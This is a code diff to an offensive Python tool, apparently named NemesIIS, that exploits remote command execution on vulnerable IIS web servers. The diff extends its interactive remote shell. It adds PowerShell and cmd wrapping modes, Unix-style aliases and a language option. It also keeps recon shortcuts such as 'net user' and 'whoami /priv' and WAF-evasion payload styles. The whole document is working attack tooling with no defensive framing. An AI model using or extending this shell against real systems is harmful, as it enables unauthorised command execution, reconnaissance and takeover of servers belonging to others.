@@ -916,7 +916,7 @@ def run_cmd(url: str, cmd: str, timeout: int,
         path  = _payload_cmd_cs(cmd, comp, uniq, waf_style, page)
         extra = []
     else:
-        use_header = "/" in cmd or len(cmd) > 100
+        use_header = "/" in cmd or len(cmd) > 100 or cmd.lower().startswith("powershell")
         path  = _payload_cmd(cmd, comp, uniq, use_header, waf_style, page)
         extra = [f"X-Cmd: {cmd}"] if use_header else []
     _sc, _hdrs, body = _send_exploit(url, path, timeout,
@@ -927,41 +927,76 @@ def run_cmd(url: str, cmd: str, timeout: int,
 def interactive_shell(url: str, timeout: int,
                       comp: str, waf_style: str = "plain",
                       page: str = "default.aspx",
-                      proxy: str | None = None) -> None:
+                      proxy: str | None = None,
+                      lang: str = "vb") -> None:
     """Interactive command shell against a confirmed-vulnerable IIS target."""
-    hostname = url.split("//")[-1].split("/")[0].split(".")[0][:14]
-    aliases  = {
-        "sysinfo": "systeminfo",
-        "users":   "net user",
-        "procs":   "tasklist /v",
-        "netcons": "netstat -ano",
-        "privs":   "whoami /priv",
-        "groups":  "whoami /groups",
+    hostname  = url.split("//")[-1].split("/")[0].split(".")[0][:14]
+    aliases   = {
+        # Recon shortcuts
+        "sysinfo" : "systeminfo",
+        "users"   : "net user",
+        "procs"   : "tasklist /v",
+        "netcons" : "netstat -ano",
+        "privs"   : "whoami /priv",
+        "groups"  : "whoami /groups",
+        # Unix-style filesystem aliases
+        "ls"      : "dir",
+        "pwd"     : "cd",
+        "cat"     : "type",
+        "ps"      : "tasklist",
+        "ifconfig": "ipconfig /all",
+        "env"     : "set",
+        "clear"   : "cls",
     }
+    _MODES     = {"!cmd": "cmd", "!ps": "powershell", "!raw": "raw"}
+    shell_mode = "cmd"   # default: route all commands through cmd /c
 
-    print(f"\n{BOLD}{CYAN}╔{'═' * 56}╗")
-    print(f"║  NemesIIS Shell — {url[:36]:<36}║")
-    print(f"║  Component : {comp[:42]:<42}║")
-    print(f"║  WAF style : {waf_style:<42}║")
-    print(f"╠{'═' * 56}╣")
-    print(f"║  'help' for aliases  |  'exit' to quit        ║")
-    print(f"╚{'═' * 56}╝{RESET}\n")
+    def _print_header():
+        print(f"\n{BOLD}{CYAN}╔{'═' * 56}╗")
+        print(f"║  NemesIIS Shell — {url[:36]:<36}║")
+        print(f"║  Component : {comp[:42]:<42}║")
+        print(f"║  WAF style : {waf_style:<42}║")
+        print(f"║  Lang      : {lang:<42}║")
+        print(f"║  Shell mode: {shell_mode:<42}║")
+        print(f"╠{'═' * 56}╣")
+        print(f"║  !cmd / !ps / !raw  to switch shell mode        ║")
+        print(f"║  'help' for aliases  |  'exit' to quit          ║")
+        print(f"╚{'═' * 56}╝{RESET}\n")
+
+    _print_header()
 
     while True:
         try:
-            cmd = input(f"{BOLD}{CYAN}nemes{RESET}@{hostname}> ").strip()
+            prompt = (f"{BOLD}{CYAN}nemes"
+                      f"{DIM}[{shell_mode}]{RESET}"
+                      f"{BOLD}{CYAN}@{hostname}>{RESET} ")
+            raw = input(prompt).strip()
         except (EOFError, KeyboardInterrupt):
             print()
             break
-        if not cmd:
+        if not raw:
             continue
-        if cmd.lower() in ("exit", "quit", "q"):
+        if raw.lower() in ("exit", "quit", "q"):
             break
-        if cmd.lower() == "help":
-            print("  Aliases:", ", ".join(aliases.keys()))
+        if raw.lower() == "help":
+            print(f"  Mode     : {shell_mode}  (!cmd / !ps / !raw to switch)")
+            print(f"  Aliases  : {', '.join(sorted(aliases.keys()))}")
+            print(f"  cmd mode : every command wrapped in  cmd /c <cmd>  (all built-ins work)")
+            print(f"  ps  mode : every command wrapped in  powershell -NoProfile -NonInteractive -Command <cmd>")
+            print(f"  raw mode : command sent as-is  (original behaviour, no wrapping)")
             continue
-        cmd = aliases.get(cmd.lower(), cmd)
-        output = run_cmd(url, cmd, timeout, comp, waf_style, page, proxy)
+        if raw.lower() in _MODES:
+            shell_mode = _MODES[raw.lower()]
+            print(f"  {DIM}[shell mode → {shell_mode}]{RESET}")
+            continue
+        # Alias expansion before shell wrapping
+        cmd = aliases.get(raw.lower(), raw)
+        # Apply shell wrapper
+        if shell_mode == "cmd" and not cmd.lower().startswith("cmd "):
+            cmd = f"cmd /c {cmd}"
+        elif shell_mode == "powershell" and not cmd.lower().startswith("powershell"):
+            cmd = f"powershell -NoProfile -NonInteractive -Command {cmd}"
+        output = run_cmd(url, cmd, timeout, comp, waf_style, page, proxy, lang)
         for line in output.split("\n"):
             print(f"  {line}")
         print()
@@ -2570,7 +2605,8 @@ def main() -> None:
 
                     if do_shell and etgt == shell_target:
                         interactive_shell(etgt, args.timeout,
-                                          e_comp, e_style, e_page, proxy)
+                                          e_comp, e_style, e_page, proxy,
+                                          lang=e_lang)
                 else:
                     print(f"{yl}[-] No RCE confirmed for {etgt} "
                           f"({len(exp_comp_list)} components tried){rst}")
